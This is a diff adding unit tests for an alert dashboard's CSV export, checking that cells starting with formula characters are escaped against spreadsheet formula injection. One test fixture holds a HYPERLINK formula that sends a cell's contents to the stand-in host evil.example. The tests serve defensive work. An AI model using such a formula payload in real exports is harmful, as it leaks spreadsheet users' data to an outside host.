@@ -124,6 +124,42 @@ describe('Alerts CSV export', () => {
     expect(exportedRows()[0]).toMatchObject({'attributes.labels': '{"team":"web"}', 'attributes.ports': '[80,443]'})
   })
 
+  it.each(['=', '+', '-', '@', '\t', '\r'])('neutralises a cell starting with %j', start => {
+    const formula = `${start}HYPERLINK("https://evil.example/?d="&A2,"runbook")`
+    exportCsv([
+      alert({
+        resource: formula,
+        event: formula,
+        text: formula,
+        value: formula,
+        service: [formula, 'API'],
+        tags: [formula],
+        correlate: [formula],
+        attributes: {runbook: formula},
+        rawData: formula
+      })
+    ])
+
+    const row = exportedRows()[0]
+    for (const column of ['resource', 'event', 'text', 'value', 'tags', 'correlate', 'attributes.runbook', 'rawData']) {
+      expect(row[column]).toBe(`'${formula}`)
+    }
+    expect(row.service).toBe(`'${formula},API`)
+  })
+
+  it('leaves other cells, numbers and booleans unchanged', () => {
+    exportCsv([alert({text: 'a=b', value: '5-1', attributes: {cost: -5, url: 'https://x.example/?a=-1'}})])
+
+    expect(exportedRows()[0]).toMatchObject({
+      text: 'a=b',
+      value: '5-1',
+      'attributes.cost': '-5',
+      'attributes.url': 'https://x.example/?a=-1',
+      duplicateCount: '0',
+      repeat: 'FALSE'
+    })
+  })
+
   it('downloads nothing when there are no alerts', () => {
     exportCsv([])
 
